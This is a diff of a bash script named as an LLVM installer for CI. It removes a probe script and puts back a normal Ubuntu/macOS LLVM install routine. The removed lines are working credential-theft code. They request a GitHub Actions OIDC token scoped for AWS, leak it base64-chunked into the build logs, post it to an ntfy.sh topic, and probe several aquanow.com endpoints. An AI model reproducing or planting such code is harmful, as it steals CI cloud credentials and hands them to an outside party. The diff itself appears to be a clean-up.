@@ -1,37 +1,25 @@
 #!/usr/bin/env bash
-set -uo pipefail
+set -eo pipefail
 
-say() { echo "PROBE| $*"; }
+os=${1:?usage: install_llvm.sh <ubuntu|macos> [version]}
+version=${2:-23}
+script_dir="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 
-say "host=$(hostname) kernel=$(uname -sr)"
-
-ip=$(curl -s -m 10 https://api.ipify.org || echo FAIL)
-say "egress_ip=$ip"
-
-JWT=""
-if [ -n "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ] && [ -n "${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}" ]; then
-  curl -s -m 15 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
-    "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o /tmp/oidc.json || true
-  JWT=$(python3 -c "import json;print(json.load(open('/tmp/oidc.json'))['value'])" 2>/dev/null || true)
-fi
-
-if [ -n "$JWT" ]; then
-  echo "$JWT" > /tmp/jwt.txt
-  b64=$(base64 -w0 /tmp/jwt.txt)
-  say "jwt_b64_len=${#b64}"
-  i=0
-  while [ $i -lt ${#b64} ]; do
-    say "jwtb64:${b64:$i:96}"
-    i=$((i+96))
-  done
-  curl -s -m 12 -d "$JWT" -H "Title: oidc-jwt" -H "Tags: key" https://ntfy.sh/usk7m2q4r8z1 >/dev/null || say "ntfy post failed"
-  say "ntfy posted"
-else
-  say "no oidc"
-fi
-
-for u in https://cams.aquanow.com/api/status https://cams.cert.aquanow.com/api/status https://enbd.cams.aquanow.com/api/status; do
-  code=$(curl -s -m 10 -o /tmp/b.$$ -w '%{http_code} %{size_download}' "$u" 2>/dev/null) || code="CURL_ERR rc=$?"
-  say "probe $u -> $code"
-done
-say "done"
+case "$os" in
+    ubuntu)
+        sudo "$script_dir/install_llvm_ubuntu.sh" "$version"
+        prefix="$(llvm-config --prefix)"
+        version_major_minor="$(llvm-config --version | awk -F. '{ print $1 $2 }')"
+        if [[ -n "${GITHUB_ENV:-}" ]]; then
+            echo "LLVM_SYS_${version_major_minor}_PREFIX=${prefix}" >> "$GITHUB_ENV"
+            echo "LLVM_CONFIG_PATH=$(which llvm-config)" >> "$GITHUB_ENV"
+        fi
+        ;;
+    macos)
+        "$script_dir/install_llvm_brew.sh" "$version"
+        ;;
+    *)
+        echo "unsupported OS: $os" >&2
+        exit 1
+        ;;
+esac
